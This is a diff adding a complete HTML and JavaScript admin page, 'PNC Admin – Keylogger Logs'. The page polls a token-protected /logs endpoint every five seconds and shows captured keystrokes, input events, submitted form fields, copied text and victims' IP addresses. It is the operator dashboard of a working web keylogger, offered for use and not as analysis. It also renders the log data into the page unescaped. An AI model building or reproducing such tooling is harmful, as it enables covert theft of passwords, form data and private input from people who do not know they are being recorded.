@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>PNC Admin | Log Viewer</title>
+  <style>
+    body { font-family: monospace; background: #0a0a0a; color: #00ff00; padding: 20px; }
+    h1 { color: #00ff00; }
+    table { width: 100%; border-collapse: collapse; margin-top: 20px; }
+    th, td { border: 1px solid #00ff00; padding: 8px; text-align: left; word-break: break-all; }
+    th { background: #1a1a1a; }
+    .timestamp { color: #aaa; }
+    .badge { display: inline-block; background: #00ff00; color: #000; padding: 2px 6px; border-radius: 3px; font-size: 12px; }
+    input { padding: 8px; border: 1px solid #00ff00; background: #111; color: #00ff00; margin-bottom: 10px; }
+    button { padding: 8px 16px; background: #00ff00; border: none; color: #000; cursor: pointer; }
+    .refresh { margin-left: 10px; }
+  </style>
+</head>
+<body>
+  <h1>🔐 PNC Admin – Keylogger Logs</h1>
+  <input type="text" id="searchBox" placeholder="Search logs..." oninput="renderLogs()">
+  <span id="totalLogs" class="badge"></span>
+  <button onclick="fetchLogs()" class="refresh">Refresh Now</button>
+  <table id="logTable">
+    <thead>
+      <tr>
+        <th>Timestamp</th>
+        <th>IP</th>
+        <th>Type</th>
+        <th>Key / Data</th>
+        <th>Element</th>
+        <th>Full Value</th>
+      </tr>
+    </thead>
+    <tbody></tbody>
+  </table>
+
+  <script>
+    const TOKEN = new URLSearchParams(window.location.search).get('token') || '';
+    if (!TOKEN) {
+      document.body.innerHTML = '<h1 style="color:red;">Missing token parameter</h1>';
+    }
+
+    let logs = [];
+
+    async function fetchLogs() {
+      try {
+        const res = await fetch(`/logs?token=${TOKEN}`);
+        if (!res.ok) throw new Error('Auth failed');
+        logs = await res.json();
+        renderLogs();
+      } catch (err) {
+        console.error(err);
+        document.getElementById('logTable').innerHTML = '<tr><td colspan="6" style="color:red;">Access denied or server error.</td></tr>';
+      }
+    }
+
+    function renderLogs() {
+      const search = document.getElementById('searchBox').value.toLowerCase();
+      const filtered = logs.filter(log =>
+        JSON.stringify(log).toLowerCase().includes(search)
+      );
+      document.getElementById('totalLogs').textContent = `${filtered.length} log(s)`;
+      const tbody = document.querySelector('#logTable tbody');
+      tbody.innerHTML = filtered.map(log => {
+        // Extract key data for display
+        let keyData = '';
+        if (log.type === 'keydown') {
+          keyData = `Key: ${log.key} (${log.code}) | ctrl:${log.ctrlKey},shift:${log.shiftKey}`;
+        } else if (log.type === 'input') {
+          keyData = `Input: ${log.inputType} | data: ${log.data || 'none'}`;
+        } else if (log.type === 'form_submit') {
+          keyData = `Form: ${log.formId} | Fields: ${JSON.stringify(log.fields).substring(0, 80)}`;
+        } else if (log.type === 'copy') {
+          keyData = `Copied: ${log.copiedText.substring(0, 60)}`;
+        } else {
+          keyData = JSON.stringify(log).substring(0, 60);
+        }
+        const elementInfo = log.elementInfo ? `${log.elementInfo.tag}#${log.elementInfo.id || ''} ${log.elementInfo.name || ''}` : 'N/A';
+        const fullValue = log.currentValue ? log.currentValue.substring(0, 50) : (log.copiedText ? log.copiedText.substring(0, 50) : '');
+        return `<tr>
+          <td class="timestamp">${new Date(log.timestamp).toLocaleString()}</td>
+          <td>${log.ip}</td>
+          <td><span class="badge">${log.type}</span></td>
+          <td>${keyData}</td>
+          <td>${elementInfo}</td>
+          <td>${fullValue}</td>
+        </tr>`;
+      }).join('');
+    }
+
+    // Auto-refresh every 5 seconds
+    setInterval(fetchLogs, 5000);
+    fetchLogs(); // initial load
+  </script>
+</body>
+</html>
